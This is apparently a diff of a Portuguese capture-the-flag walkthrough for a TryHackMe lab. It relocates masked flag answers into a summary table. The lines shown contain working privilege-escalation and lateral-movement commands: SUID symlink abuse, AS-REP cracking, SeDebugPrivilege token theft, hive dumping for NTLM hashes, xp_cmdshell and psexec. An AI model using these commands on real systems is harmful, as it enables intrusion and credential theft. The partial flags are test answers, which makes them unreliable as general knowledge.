@@ -45,8 +45,6 @@ find /home -name user.txt -type f -print
 cat /home/web/user.txt
 ```
 
-Resposta: `THM{82f...}`
-
 ### WEB - elevação para root
 
 Procure binários SUID e examine `/usr/local/bin/patch_note`. Ele escreve uma nota no arquivo `/home/web/chatbot/changelog` com privilégios de root. O caminho é manipulável pelo usuário WEB. Gere um par de chaves **novo** na máquina de ataque, copie somente a chave pública para o shell WEB, substitua `changelog` por um link simbólico para `/root/.ssh/authorized_keys` e entregue a chave pública ao programa. Conecte-se por SSH como root e leia a flag.
@@ -61,8 +59,6 @@ ssh-keygen -t ed25519 -f ~/hoppers-origin/web_root -N ''
 ssh -i ~/hoppers-origin/web_root root@"$WEB"
 cat /root/root.txt
 ```
-
-Resposta: `THM{583...}`
 
 ## 3. DB - chave protegida e pivô SSH
 
@@ -79,8 +75,6 @@ chmod 600 db_access.key
 ssh -i db_access.key -o KexAlgorithms=curve25519-sha256 <ALIAS>@"$DB"
 cat /user.txt
 ```
-
-Resposta: `THM{114...}`
 
 Mantenha um túnel SOCKS e configure `proxychains4` com `socks5 127.0.0.1 1080`. Teste o acesso à primeira máquina Windows a partir da máquina de ataque escolhida.
 
@@ -103,8 +97,6 @@ john --format=krb5asrep --wordlist=/usr/share/wordlists/rockyou.txt asrep.txt
 proxychains4 -q nxc winrm "$SERVER1" -u qw2.amy.young \
   -p '<SENHA_DE_AMY>' -d ai.vanchat.loc -X 'Get-Content C:/user.txt'
 ```
-
-Resposta: `THM{20f...}`
 
 ### SERVER1 - AlwaysInstallElevated
 
@@ -134,8 +126,6 @@ Start-Process PowerShell -Verb RunAs
 Get-Content C:/Users/Administrator/root.txt
 ```
 
-Resposta: `THM{d93...}`
-
 ## 5. SERVER2 - DPAPI e SeDebugPrivilege
 
 No SERVER1 como administrador local, `SharpDPAPI.exe machinetriage` precisa do contexto SYSTEM para abrir os segredos de máquina. Crie uma tarefa agendada curta nesse contexto, grave a saída em um arquivo local e procure a credencial de `AI\qw1.brian.singh`. Remova a tarefa depois de copiar a credencial para um arquivo privado da máquina de ataque. A conta Brian abre WinRM no SERVER2 `.102`.
@@ -152,8 +142,6 @@ proxychains4 -q nxc winrm "$SERVER2" -u qw1.brian.singh \
   -p '<SENHA_DPAPI>' -d ai.vanchat.loc -X 'Get-Content C:/user.txt'
 ```
 
-Resposta: `THM{d62...}`
-
 ### SERVER2 - SYSTEM e hash da máquina
 
 `whoami /priv` revela `SeDebugPrivilege` no token de Brian. Use uma implementação de laboratório de SeDebug para duplicar o token do processo `winlogon` e iniciar um processo como SYSTEM. Confirme `whoami` antes de ler a flag. Execute o mesmo caminho para salvar os hives `SYSTEM` e `SECURITY`; `secretsdump` extrai o hash NTLM da conta de máquina `SERVER2$`.
@@ -166,8 +154,6 @@ Get-Content C:/ProgramData/system-proof.txt
 C:/ProgramData/SeDebugPrivesc.exe <PID_WINLOGON> "cmd.exe /c type C:\Users\Administrator\root.txt > C:\ProgramData\server2-root.txt"
 Get-Content C:/ProgramData/server2-root.txt
 ```
-
-Resposta: `THM{496...}`
 
 ```powershell
 C:/ProgramData/SeDebugPrivesc.exe <PID_WINLOGON> "cmd.exe /c reg save HKLM\SYSTEM C:\ProgramData\system.hiv /y"
@@ -197,15 +183,11 @@ proxychains4 -q nxc winrm "$SERVER2" --port 15985 \
   -X 'Get-Content C:/user.txt'
 ```
 
-Resposta: `THM{1da...}`
-
 ```bash
 proxychains4 -q nxc winrm "$SERVER2" --port 15985 \
   -u QW0.HANNAH.HARDY -p '<SENHA_TEMP>' -d ai.vanchat.loc \
   -X 'Get-Content C:/Users/Administrator/root.txt'
 ```
-
-Resposta: `THM{c4b...}`
 
 ## 7. VANCHAT.LOC - relação de confiança
 
@@ -237,14 +219,10 @@ impacket-psexec -k -no-pass ai.vanchat.loc/Administrator@RDC1.vanchat.loc \
   'cmd.exe /c type C:\user.txt'
 ```
 
-Resposta: `THM{e36...}`
-
 ```bash
 impacket-psexec -k -no-pass ai.vanchat.loc/Administrator@RDC1.vanchat.loc \
   'cmd.exe /c type C:\Users\Administrator\root.txt'
 ```
-
-Resposta: `THM{cf6...}`
 
 ## 8. SERVER3 - conta Abdul
 
@@ -264,15 +242,11 @@ proxychains4 -q nxc winrm "$SERVER2" --port 45985 \
   -X 'Get-Content C:/user.txt'
 ```
 
-Resposta: `THM{a89...}`
-
 ```bash
 proxychains4 -q nxc winrm "$SERVER2" --port 45985 \
   -u QW1.ABDUL.CAMPBELL -p '<SENHA_TEMP>' -d vanchat.loc \
   -X 'Get-Content C:/Users/Administrator/root.txt'
 ```
-
-Resposta: `THM{4fc...}`
 
 ## 9. SERVER4 - linked server SQL
 
@@ -290,13 +264,9 @@ EXEC ('xp_cmdshell ''whoami''') AT TBFC_LS;
 EXEC ('xp_cmdshell ''type C:\user.txt''') AT TBFC_LS;
 ```
 
-Resposta: `THM{b79...}`
-
 ```sql
 EXEC ('xp_cmdshell ''type C:\Users\Administrator\root.txt''') AT TBFC_LS;
 ```
-
-Resposta: `THM{c58...}`
 
 ## 10. TBFC.LOC - modelo de certificado e controlador final
 
@@ -367,8 +337,6 @@ proxychains4 -q nxc smb "$SERVER2" --port 6445 \
 cat tbfc-user.txt
 ```
 
-Resposta: `THM{f33...}`
-
 ```bash
 proxychains4 -q nxc smb "$SERVER2" --port 6445 \
   -u '<USUARIO_TEMP>' -p '<SENHA_GERADA>' -d tbfc.loc \
@@ -376,6 +344,31 @@ proxychains4 -q nxc smb "$SERVER2" --port 6445 \
 head -n 1 tbfc-root.txt
 ```
 
-Resposta: `THM{449...}`
-
 Envie as 17 respostas no painel da sala.
+
+## Perguntas e respostas mascaradas
+
+| Tarefa | # | Pergunta | Resposta mascarada |
+| --- | --- | --- | --- |
+| 1 | 1 | WEB - `user.txt` | `THM{82f...}` |
+| 1 | 2 | WEB - `root.txt` | `THM{583...}` |
+| 1 | 3 | DB - `user.txt` | `THM{114...}` |
+| 1 | 4 | SERVER1 - `user.txt` | `THM{20f...}` |
+| 1 | 5 | SERVER1 - `root.txt` | `THM{d93...}` |
+| 1 | 6 | SERVER2 - `user.txt` | `THM{d62...}` |
+| 1 | 7 | SERVER2 - `root.txt` | `THM{496...}` |
+| 1 | 8 | AI.VANCHAT.LOC - `user.txt` | `THM{1da...}` |
+| 1 | 9 | AI.VANCHAT.LOC - `root.txt` | `THM{c4b...}` |
+| 1 | 10 | VANCHAT.LOC - `user.txt` | `THM{e36...}` |
+| 1 | 11 | VANCHAT.LOC - `root.txt` | `THM{cf6...}` |
+| 1 | 12 | SERVER3 - `user.txt` | `THM{a89...}` |
+| 1 | 13 | SERVER3 - `root.txt` | `THM{4fc...}` |
+| 1 | 14 | SERVER4 - `user.txt` | `THM{b79...}` |
+| 1 | 15 | SERVER4 - `root.txt` | `THM{c58...}` |
+| 1 | 16 | TBFC.LOC - `user.txt` | `THM{f33...}` |
+| 1 | 17 | TBFC.LOC - `root.txt` | `THM{449...}` |
+
+## Arquivos auxiliares
+
+- [gerar_csr_tbfc.py](scripts/gerar_csr_tbfc.py) - Gera a solicitação de certificado usada no fluxo TBFC.
+- [permitir_inscricao_tbfc.ps1](scripts/permitir_inscricao_tbfc.ps1) - Concede temporariamente à conta de máquina o direito de inscrição no modelo de certificado e salva a ACL para restauração.
